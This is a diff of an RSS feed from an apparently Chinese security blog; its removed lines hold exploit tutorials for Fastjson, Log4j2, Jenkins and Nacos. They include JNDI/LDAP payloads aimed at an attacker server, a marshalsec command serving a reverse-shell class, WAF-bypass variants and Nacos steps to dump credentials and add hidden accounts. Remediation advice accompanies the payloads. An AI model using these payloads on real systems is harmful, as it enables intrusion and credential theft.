@@ -25,8 +25,7 @@
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;Confluence 不暴露公网
 &lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;WAF 拦截 X-Atlassian-Token 异常值&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;h2 id="五小结"&gt;五、小结
-&lt;/h2&gt;&lt;p&gt;Confluence OGNL 注入是典型的未授权代码执行漏洞。防御核心是&lt;strong&gt;升级版本 + 网络隔离&lt;/strong&gt;。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088193/" &gt;Nacos 未授权&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088181/" &gt;用友 NC 常见入口&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088195/" &gt;Fastjson 反序列化&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088179/" &gt;ThinkPHP 5.x RCE&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Fastjson 反序列化：版本表、最小 payload 与打不通排查</title><link>https://www.souljian.cn/p/751088195/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088195/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;/h2&gt;&lt;p&gt;Confluence OGNL 注入是典型的未授权代码执行漏洞。防御核心是&lt;strong&gt;升级版本 + 网络隔离&lt;/strong&gt;。&lt;/p&gt;</description></item><item><title>Fastjson 反序列化：版本表、最小 payload 与打不通排查</title><link>https://www.souljian.cn/p/751088195/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088195/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="第一屏版本对不上就别打"&gt;第一屏：版本对不上就别打
 &lt;/h2&gt;&lt;table&gt;
 &lt;thead&gt;
@@ -74,30 +73,7 @@
 &lt;/tr&gt;
 &lt;/tbody&gt;
 &lt;/table&gt;
-&lt;p&gt;先判断目标用的是不是 Fastjson：随便发个畸形 JSON，报错里出现 &lt;code&gt;com.alibaba.fastjson.JSONException&lt;/code&gt; 就是。Jackson 的报错长得完全不一样（&lt;code&gt;UnrecognizedPropertyException&lt;/code&gt;）。&lt;/p&gt;
-&lt;h2 id="最小验证只要一个-dns-回显"&gt;最小验证（只要一个 DNS 回显）
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="JSON"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-json" data-lang="json"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;{&lt;/span&gt;&lt;span class="nt"&gt;&amp;#34;@type&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;java.net.Inet4Address&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="nt"&gt;&amp;#34;val&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;&amp;lt;你的 dnslog 子域&amp;gt;&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;}&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;这条不依赖 gadget、不依赖 JDK 版本、不写文件，只在目标做一次 DNS 解析。DNSLog 上有记录，就证明反序列化被触发了。&lt;strong&gt;先跑这条，再考虑 JNDI。&lt;/strong&gt;&lt;/p&gt;
-&lt;p&gt;JNDI 那条：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="JSON"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-json" data-lang="json"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="p"&gt;{&lt;/span&gt;&lt;span class="nt"&gt;&amp;#34;@type&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;com.sun.rowset.JdbcRowSetImpl&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="nt"&gt;&amp;#34;dataSourceName&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;&lt;span class="s2"&gt;&amp;#34;ldap://&amp;lt;你的 ldap 服务&amp;gt;:1389/Exploit&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;,&lt;/span&gt;&lt;span class="nt"&gt;&amp;#34;autoCommit&amp;#34;&lt;/span&gt;&lt;span class="p"&gt;:&lt;/span&gt;&lt;span class="kc"&gt;true&lt;/span&gt;&lt;span class="p"&gt;}&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;前提是目标能出网、JDK 没关 &lt;code&gt;com.sun.jndi.ldap.object.trustURLCodebase&lt;/code&gt;（8u191 之后默认关），关了就改本地 gadget 链。&lt;/p&gt;
-&lt;h2 id="打不通怎么查"&gt;打不通怎么查
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;DNS 都没回&lt;/strong&gt;：说明 &lt;code&gt;@type&lt;/code&gt; 没被解析，可能根本不是 Fastjson，或者入口在别的字段（比如被包了一层 &lt;code&gt;{&amp;quot;data&amp;quot;:...}&lt;/code&gt;）。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;DNS 回了但 RCE 没成&lt;/strong&gt;：JDK 版本挡住远程类加载，换本地 gadget 或 TomcatEcho 型 payload。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;出不了网&lt;/strong&gt;：目标在内网，DNS 也不通，只能走本地链，先确认依赖里有没有 CC、CB。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;WAF 拦 &lt;code&gt;@type&lt;/code&gt;&lt;/strong&gt;：试 &lt;code&gt;\u0040type&lt;/code&gt;、字段顺序打乱、嵌套一层数组。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;报错提示 &lt;code&gt;autoType is not support&lt;/code&gt;&lt;/strong&gt;：服务端显式关了，这条路到头。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;目标其实是 fastjson2&lt;/strong&gt;：&lt;code&gt;com.alibaba.fastjson2&lt;/code&gt; 的绕过面不一样，别拿 1.x 的 payload 硬套。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h2 id="修复"&gt;修复
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;升到 &lt;strong&gt;1.2.83&lt;/strong&gt; 以上，这不是&amp;quot;建议&amp;quot;，是底线。&lt;/li&gt;
-&lt;li&gt;加 &lt;code&gt;safeMode&lt;/code&gt;：&lt;code&gt;ParserConfig.getGlobalInstance().setSafeMode(true)&lt;/code&gt;，或在 &lt;code&gt;fastjson.properties&lt;/code&gt; 里写 &lt;code&gt;fastjson.parser.safeMode=true&lt;/code&gt;。&lt;/li&gt;
-&lt;li&gt;真不需要 AutoType 就彻底关掉，并且不要用 &lt;code&gt;autoTypeSupport=true&lt;/code&gt; 的&amp;quot;临时方案&amp;quot;。&lt;/li&gt;
-&lt;li&gt;长期方案是换 Jackson + 白名单 DTO，Fastjson 1.x 的历史包袱太重。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088181/" &gt;用友 NC 常见入口&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088158/" &gt;WebLogic-CVE-2020-14&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088193/" &gt;Nacos 未授权&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088186/" &gt;Log4j2 复现&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Jenkins 未授权：三个入口与版本判法</title><link>https://www.souljian.cn/p/751088127/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088127/</guid><description>&lt;h2 id="第一屏先看版本头"&gt;第一屏：先看版本头
+&lt;p&gt;先判断目标用的是不是 Fastjson：随便发个畸形 JSON，报错里出现 &lt;code&gt;com.alibaba.fastjson.JSONException&lt;/code&gt; 就是。Jackson 的报错长得完全不一样（&lt;code&gt;UnrecognizedPropertyException&lt;/code&gt;）。&lt;/p&gt;</description></item><item><title>Jenkins 未授权：三个入口与版本判法</title><link>https://www.souljian.cn/p/751088127/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088127/</guid><description>&lt;h2 id="第一屏先看版本头"&gt;第一屏：先看版本头
 &lt;/h2&gt;&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -sI https://target/ &lt;span class="p"&gt;|&lt;/span&gt; grep -i x-jenkins&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
 &lt;p&gt;返回 &lt;code&gt;X-Jenkins: 2.xxx&lt;/code&gt; 就把版本拿到了。这一步比任何扫描都准。&lt;/p&gt;
 &lt;table&gt;
@@ -132,118 +108,7 @@
 &lt;/tbody&gt;
 &lt;/table&gt;
 &lt;h2 id="最小验证无害"&gt;最小验证（无害）
-&lt;/h2&gt;&lt;p&gt;先确认匿名能读：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s https://target/api/json &lt;span class="p"&gt;|&lt;/span&gt; head -40&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;能看到任务列表就是匿名可读。再判是不是老版本：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s -o /dev/null -w &lt;span class="s2"&gt;&amp;#34;%{http_code}&amp;#34;&lt;/span&gt; &lt;span class="se"&gt;\
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; &lt;span class="s2"&gt;&amp;#34;https://target/securityRealm/user/admin/descriptorByName/jenkins.security.ApiTokenProperty/generateNewToken&amp;#34;&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;回 200/302 而不是 404，说明动态路由可达，老版本 RCE 有机会。&lt;/p&gt;
-&lt;h2 id="为什么-ci-服务器特别危险"&gt;为什么 CI 服务器特别危险
-&lt;/h2&gt;&lt;p&gt;Jenkins 天然持有：代码仓库凭据、镜像仓库口令、部署用的 SSH key、云厂商 AK。&lt;strong&gt;它被拿下，等于整条交付链被拿下&lt;/strong&gt;，比拿一台普通 Web 服务器严重得多。&lt;/p&gt;
-&lt;p&gt;所以实战里 Jenkins 的优先级高于一般资产，判到未授权就先看凭据，而不是先想 RCE。&lt;/p&gt;
-&lt;h2 id="打不通怎么查"&gt;打不通怎么查
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;X-Jenkins&lt;/code&gt; 头被去掉&lt;/strong&gt;：反向代理抹了头，看 &lt;code&gt;/api/json&lt;/code&gt; 里的版本字段或报错页。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;/script 回 403&lt;/strong&gt;：需要登录，走老版本动态路由那条。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;动态路由也 404&lt;/strong&gt;：版本已经修了（2.138+），这条路结束。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;有登录页但匿名可读&lt;/strong&gt;：只泄露信息，不含 RCE，报告按中危写，别夸大。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;h2 id="加固"&gt;加固
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;关闭匿名读：&lt;code&gt;Configure Global Security&lt;/code&gt; 里去掉 &lt;code&gt;Anyone can do anything&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;升级到 2.138.1 / LTS 2.121.3 以上，彻底修掉 CVE-2018-1000861&lt;/li&gt;
-&lt;li&gt;Jenkins &lt;strong&gt;绝不暴露公网&lt;/strong&gt;，只在内网或 VPN 后&lt;/li&gt;
-&lt;li&gt;凭据用 Jenkins Credentials 存，别写在 Job 脚本里&lt;/li&gt;
-&lt;li&gt;开审计插件，记录谁在 &lt;code&gt;/script&lt;/code&gt; 里跑过什么&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h2 id="常见误解"&gt;常见误解
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;「Jenkins 只是个构建工具」&lt;/strong&gt;：它是凭据中心 + 部署入口，价值等于运维堡垒机。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;「有登录页就没问题」&lt;/strong&gt;：匿名可读 + 老版本动态路由，两样都不需要账号。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;「升级 Jenkins 很麻烦」&lt;/strong&gt;：比被拿一次便宜得多。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088193/" &gt;Nacos 未授权&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088186/" &gt;Log4j2 复现&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088181/" &gt;用友 NC 常见入口&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088195/" &gt;Fastjson 反序列化&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Log4j2 复现：版本条件、payload 与打不出去的排查</title><link>https://www.souljian.cn/p/751088186/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088186/</guid><description>&lt;p&gt;Log4Shell 出来那阵，我照着网上的复现步骤搭了一遍靶场，DNS 一直没记录，排查两天才发现是 JDK 版本把远程类加载关掉了。这篇把版本条件、payload、以及&amp;quot;打不出去怎么查&amp;quot;放在最前面。&lt;/p&gt;
-&lt;h2 id="你的版本在不在射程内"&gt;你的版本在不在射程内
-&lt;/h2&gt;&lt;table&gt;
-&lt;thead&gt;
-&lt;tr&gt;
-&lt;th&gt;组件&lt;/th&gt;
-&lt;th&gt;状态&lt;/th&gt;
-&lt;th&gt;说明&lt;/th&gt;
-&lt;/tr&gt;
-&lt;/thead&gt;
-&lt;tbody&gt;
-&lt;tr&gt;
-&lt;td&gt;log4j-core 2.0-beta9 ~ 2.14.1&lt;/td&gt;
-&lt;td&gt;受影响&lt;/td&gt;
-&lt;td&gt;lookup 默认开启，&lt;code&gt;${jndi:...}&lt;/code&gt; 会被解析&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;2.15.0&lt;/td&gt;
-&lt;td&gt;部分修复&lt;/td&gt;
-&lt;td&gt;默认关掉 LDAP 远程类加载，但特定场景仍可绕&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;2.16.0&lt;/td&gt;
-&lt;td&gt;关闭 JNDI&lt;/td&gt;
-&lt;td&gt;移除 lookup，&lt;code&gt;formatMsgNoLookups&lt;/code&gt; 开关也随之取消&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;2.17.0 / 2.17.1&lt;/td&gt;
-&lt;td&gt;修复&lt;/td&gt;
-&lt;td&gt;2.17.0 修 DoS，2.17.1 修 2.17.0 引入的新问题，最终版本取 2.17.1+&lt;/td&gt;
-&lt;/tr&gt;
-&lt;tr&gt;
-&lt;td&gt;JDK 8u191 / 7u201 / 6u211 以上&lt;/td&gt;
-&lt;td&gt;限制&lt;/td&gt;
-&lt;td&gt;默认 &lt;code&gt;trustURLCodebase=false&lt;/code&gt;，远程类加载不可用，需要本地 gadget&lt;/td&gt;
-&lt;/tr&gt;
-&lt;/tbody&gt;
-&lt;/table&gt;
-&lt;p&gt;先确认手里这套有没有它：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;find / -name &lt;span class="s2"&gt;&amp;#34;log4j-core-*.jar&amp;#34;&lt;/span&gt; 2&amp;gt;/dev/null
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 有 Maven 项目时更直接&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;mvn dependency:tree &lt;span class="p"&gt;|&lt;/span&gt; grep log4j&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;只看 jar 名字不够，2.17.1 之后仍有 &lt;code&gt;log4j-core&lt;/code&gt;，要看版本号。&lt;/p&gt;
-&lt;h2 id="一条最小验证"&gt;一条最小验证
-&lt;/h2&gt;&lt;figure class="codeblock" data-lang="终端 / 文本"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-text" data-lang="text"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;${jndi:ldap://xxx.dnslog.cn/aaa}&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;放在任何会被写进日志的用户输入里。实践中最容易命中的几处：&lt;/p&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;code&gt;User-Agent&lt;/code&gt;、&lt;code&gt;X-Forwarded-For&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;登录框的 username 字段（很多系统会把失败登录名写进日志）&lt;/li&gt;
-&lt;li&gt;搜索框、报错页里带回显的参数&lt;/li&gt;
-&lt;li&gt;文件上传的文件名&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;&lt;strong&gt;判断&amp;quot;打出去了&amp;quot;的唯一铁证是 DNS 记录，不是页面报错。&lt;/strong&gt; 收到 dnslog 的查询记录，说明 lookup 已经执行；到这一步漏洞成立，后面只是拿 shell 的方式问题。&lt;/p&gt;
-&lt;h2 id="从-dns-到命令执行的两种处境"&gt;从 DNS 到命令执行的两种处境
-&lt;/h2&gt;&lt;p&gt;&lt;strong&gt;低版本 JDK（8u191 以前）&lt;/strong&gt;：LDAP 服务端返回远程 codebase，客户端直接加载，起一个 ldap 服务即可。&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;&lt;span class="c1"&gt;# 起一个能返回恶意类的 LDAP 服务（marshalsec 这类工具）&lt;/span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;java -cp marshalsec.jar marshalsec.jndi.LDAPRefServer &lt;span class="s2"&gt;&amp;#34;http://your-vps:8080/#Exploit&amp;#34;&lt;/span&gt; &lt;span class="m"&gt;1389&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;配套的 &lt;code&gt;Exploit.class&lt;/code&gt; 放在 vps 上，被加载时执行反弹。&lt;/p&gt;
-&lt;p&gt;&lt;strong&gt;高版本 JDK（8u191 以后，现在绝大多数目标）&lt;/strong&gt;：远程加载被禁，&lt;code&gt;ldap://&lt;/code&gt; 只能做两件事——用 LDAP 条目本身触发 JNDI 里已存在的工厂类（如 Tomcat 环境下的 &lt;code&gt;org.apache.naming.factory.BeanFactory&lt;/code&gt; + EL 处理器），或者改用 &lt;code&gt;ldap://&lt;/code&gt; 返回本地 gadget。这条路对目标环境有要求（通常是 Tomcat 中间件），不是所有目标都能打通。&lt;/p&gt;
-&lt;h2 id="打不出去按这个顺序查"&gt;打不出去，按这个顺序查
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;输入根本没进日志&lt;/strong&gt;。很多框架默认只在 &lt;code&gt;ERROR&lt;/code&gt; 级别打，正常请求不落盘。要触发异常路径（比如故意传错参数让程序报错）再验证。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;实际日志后端不是 Log4j2&lt;/strong&gt;。项目里常见 &lt;code&gt;log4j-to-slf4j&lt;/code&gt; 桥接，真正干活的是 Logback，那它不受影响，别在这上面耗时间。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;&lt;code&gt;${&lt;/code&gt; 被过滤&lt;/strong&gt;。WAF 或业务代码做了关键字拦截，试试 &lt;code&gt;$\{&lt;/code&gt;、&lt;code&gt;${::-j}&lt;/code&gt; 这类拼接写法。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;通了 DNS 但 LDAP 被墙&lt;/strong&gt;。出网只放 DNS 很常见，先确认 DNS 记录，再换协议或换利用方式。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;JDK 版本限制&lt;/strong&gt;。LDAP 服务端日志里会出现 &lt;code&gt;Remote class loading is disabled&lt;/code&gt; 之类，这不是 payload 写错，是环境不允许。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;用的是 2.15.0&lt;/strong&gt;。这个版本只是部分修复，别以为升级了就没事。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h2 id="修复与验证"&gt;修复与验证
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;升级到 &lt;strong&gt;2.17.1 或更高&lt;/strong&gt;，这是唯一彻底的做法&lt;/li&gt;
-&lt;li&gt;2.10 ~ 2.14 可临时加 &lt;code&gt;-Dlog4j2.formatMsgNoLookups=true&lt;/code&gt;（2.16 起该参数失效）&lt;/li&gt;
-&lt;li&gt;无法升级时，直接删掉 jar 里的 lookup 类：&lt;/li&gt;
-&lt;/ul&gt;
-&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;zip -d log4j-core-*.jar org/apache/logging/log4j/core/lookup/JndiLookup.class&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;ul&gt;
-&lt;li&gt;出网限制：服务器不允许主动外连 DNS/LDAP/RMI，能挡住大部分利用&lt;/li&gt;
-&lt;li&gt;修复后重放同一条 payload，dnslog 不再记录，才算验证通过&lt;/li&gt;
-&lt;/ul&gt;
-&lt;h2 id="边界"&gt;边界
-&lt;/h2&gt;&lt;p&gt;复现要在自己搭的靶场或授权环境里做。把 &lt;code&gt;${jndi:...}&lt;/code&gt; 打到别人的系统上，不管有没有拿到 shell，都已经越过授权边界了。&lt;/p&gt;
-&lt;p&gt;延伸阅读：&lt;a class="link" href="https://www.souljian.cn/p/751088195/" &gt;Fastjson 反序列化&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088193/" &gt;Nacos 未授权&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088181/" &gt;用友 NC 常见入口&lt;/a&gt; · &lt;a class="link" href="https://www.souljian.cn/p/751088127/" &gt;Jenkins 未授权&lt;/a&gt;&lt;/p&gt;</description></item><item><title>Nacos 未授权：默认配置、UA 绕过与利用链</title><link>https://www.souljian.cn/p/751088193/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088193/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
+&lt;/h2&gt;&lt;p&gt;先确认匿名能读：&lt;/p&gt;</description></item><item><title>Log4j2 复现：版本条件、payload 与打不出去的排查</title><link>https://www.souljian.cn/p/751088186/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088186/</guid><description>&lt;p&gt;Log4Shell 出来那阵，我照着网上的复现步骤搭了一遍靶场，DNS 一直没记录，排查两天才发现是 JDK 版本把远程类加载关掉了。这篇把版本条件、payload、以及&amp;quot;打不出去怎么查&amp;quot;放在最前面。&lt;/p&gt;</description></item><item><title>Nacos 未授权：默认配置、UA 绕过与利用链</title><link>https://www.souljian.cn/p/751088193/</link><pubDate>Sat, 29 Aug 2026 14:00:00 +0800</pubDate><guid>https://www.souljian.cn/p/751088193/</guid><description>&lt;p&gt;&lt;strong&gt;只对自有靶场或已获书面授权的目标使用，请勿用于非法用途。&lt;/strong&gt;&lt;/p&gt;
 &lt;h2 id="第一屏能不能打通"&gt;第一屏：能不能打通
 &lt;/h2&gt;&lt;table&gt;
 &lt;thead&gt;
@@ -276,86 +141,9 @@
 &lt;/tr&gt;
 &lt;/tbody&gt;
 &lt;/table&gt;
-&lt;p&gt;先用一条请求判死活，不猜：&lt;/p&gt;
-&lt;figure class="codeblock" data-lang="Shell"&gt;&lt;div class="highlight"&gt;&lt;pre tabindex="0" class="chroma"&gt;&lt;code class="language-bash" data-lang="bash"&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt;curl -s &lt;span class="s2"&gt;&amp;#34;http://target:8848/nacos/v1/auth/users?pageNo=1&amp;amp;pageSize=9&amp;#34;&lt;/span&gt; &lt;span class="se"&gt;\
-&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;span class="line"&gt;&lt;span class="cl"&gt; -H &lt;span class="s2"&gt;&amp;#34;User-Agent: Nacos-Server&amp;#34;&lt;/span&gt;&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;/figure&gt;
-&lt;p&gt;回 &lt;code&gt;{&amp;quot;username&amp;quot;:&amp;quot;nacos&amp;quot;,...}&lt;/code&gt; 就是裸的；回 403/401 而版本 ≤1.4.0，才需要补 UA。&lt;/p&gt;
-&lt;h2 id="打通之后能干什么"&gt;打通之后能干什么
-&lt;/h2&gt;&lt;ol&gt;
-&lt;li&gt;&lt;strong&gt;看配置&lt;/strong&gt;：&lt;code&gt;/nacos/v1/cs/configs?search=accurate&amp;amp;dataId=&amp;amp;group=&amp;amp;pageNo=1&amp;amp;pageSize=99&lt;/code&gt; 直接把微服务的数据库口令、Redis 口令、第三方 key 拉出来，这是最值钱的一步。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;加账号&lt;/strong&gt;：&lt;code&gt;POST /nacos/v1/auth/users?username=x&amp;amp;password=x&lt;/code&gt; 建一个自己的账号，后续操作留痕更少。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;改配置下发&lt;/strong&gt;：能改 &lt;code&gt;cs/configs&lt;/code&gt;，就可能把下游服务的配置改成恶意地址（供应链式影响），比拿 shell 更隐蔽。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;内存马&lt;/strong&gt;：控制台自带插件上传/表达式执行在部分版本可用，属于打到就收手的操作，验证环境里别做。&lt;/li&gt;
-&lt;/ol&gt;
-&lt;h2 id="打不通怎么查"&gt;打不通怎么查
-&lt;/h2&gt;&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;端口不对&lt;/strong&gt;：8848 是默认，改了 &lt;code&gt;server.port&lt;/code&gt; 就换；先 &lt;code&gt;nmap -p 8848,9848,7848&lt;/code&gt;。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;路径被网关改了&lt;/strong&gt;：前面挂了 Nginx 只放行 &lt;code&gt;/nacos/*&lt;/code&gt; 的部分路径，用完整路径试。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;返回 403 且版本 &amp;gt;1.4.0&lt;/strong&gt;：确实修了，放弃这条路。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;返回 200 但空 JSON&lt;/strong&gt;：能进但没有配置，集群没接业务。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Derby 默认库&lt;/strong&gt;：&lt;code&gt;nacos/nacos&lt;/code&gt; 或 &lt;code&gt;derby/derby&lt;/code&gt; 连内嵌库，某些版本控制台入口不同，以页面提示为准。&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;只开了 9848 gRPC&lt;/strong&gt;：2.x 客户端走 gRPC，HTTP 控制台可能单独关掉。&lt;/li&gt;
-&lt;/ul&gt;
-&lt;h2 id="修复"&gt;修复
